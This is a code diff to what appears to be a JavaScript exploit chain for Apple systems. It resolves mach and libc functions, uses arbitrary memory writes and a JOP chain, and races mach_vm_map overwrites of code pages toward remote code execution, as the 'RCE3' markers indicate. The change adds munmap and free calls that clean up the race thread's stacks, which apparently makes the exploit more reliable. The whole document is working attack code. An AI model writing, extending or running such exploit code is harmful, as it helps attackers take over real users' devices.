@@ -424,6 +424,7 @@
   let MACH_PORT_DEALLOCATE = func_resolve("mach_port_deallocate");
   let MACH_VM_MAP = func_resolve("mach_vm_map");
   let MMAP = func_resolve("mmap");
+  let MUNMAP = func_resolve("munmap");
   let MLOCK = func_resolve("mlock");
   let MUNLOCK = func_resolve("munlock");
   let UNAME = func_resolve("uname");
@@ -906,6 +907,11 @@
   // Spawn a tcall thread that calls mach_vm_map(OVERWRITE) with the given MO.
   // The thread runs: nanosleep(500us) → mach_vm_map(OVERWRITE) → return
   // Returns the pthread_t for joining.
+  let _cleanup_stack1_base = 0n;
+  let _cleanup_stack1_size = 0n;
+  let _cleanup_stack2_base = 0n;
+  let _cleanup_stack2_size = 0n;
+  let _cleanup_attr = 0n;
   function spawn_overwrite_thread(mo, mo_offset) {
     uwrite64(_marker_surface + 0x3F28n, 0x5350310000000000n); // "SP1\0" — enter spawn_overwrite_thread
     let control_stack_size = 8n * 0x4000n;
@@ -914,10 +920,16 @@
     if (!control_stack) { LOG("[-] control_stack alloc failed"); return 0n; }
     let data_stack = tcall_create_stack(data_stack_size);
     if (!data_stack) { LOG("[-] data_stack alloc failed"); return 0n; }
+    // Save stack base/size for cleanup after thread runs
+    _cleanup_stack1_base = control_stack.bottom - 0x4000n;
+    _cleanup_stack1_size = control_stack_size + 2n * 0x4000n;
+    _cleanup_stack2_base = data_stack.bottom - 0x4000n;
+    _cleanup_stack2_size = data_stack_size + 2n * 0x4000n;
     tcall_setup_control_stack(control_stack);
     tcall_setup_data_stack(data_stack);
     uwrite64(_marker_surface + 0x3F28n, 0x5350320000000000n); // "SP2\0" — stacks ready
     let attr = calloc(1n, 64n);
+    _cleanup_attr = attr;
     pthread_attr_init(attr);
     pthread_attr_setstacksize(attr, control_stack_size);
     pthread_attr_setstackaddr(attr, control_stack.current);
@@ -991,6 +1003,9 @@
       // Don't use pthread_join — if the JOP chain crashes, join blocks forever
       fcall(PTHREAD_DETACH, race_thread);
       usleep(2000n); // 2ms — enough for nanosleep(500us) + mach_vm_map
+      fcall(MUNMAP, _cleanup_stack1_base, _cleanup_stack1_size);
+      fcall(MUNMAP, _cleanup_stack2_base, _cleanup_stack2_size);
+      fcall(FREE, _cleanup_attr);
       uwrite64(_marker_surface + 0x3F18n, 0x5243453300000000n + try_idx); // "RCE3"+try_idx
       // Restore original mapping
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
@@ -1046,6 +1061,9 @@
       // Don't use pthread_join — if the JOP chain crashes, join blocks forever
       fcall(PTHREAD_DETACH, race_thread);
       usleep(2000n); // 2ms — enough for nanosleep(500us) + mach_vm_map
+      fcall(MUNMAP, _cleanup_stack1_base, _cleanup_stack1_size);
+      fcall(MUNMAP, _cleanup_stack2_base, _cleanup_stack2_size);
+      fcall(FREE, _cleanup_attr);
       // Re-map pc_address back to original physical page
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       if (kr != KERN_SUCCESS) {
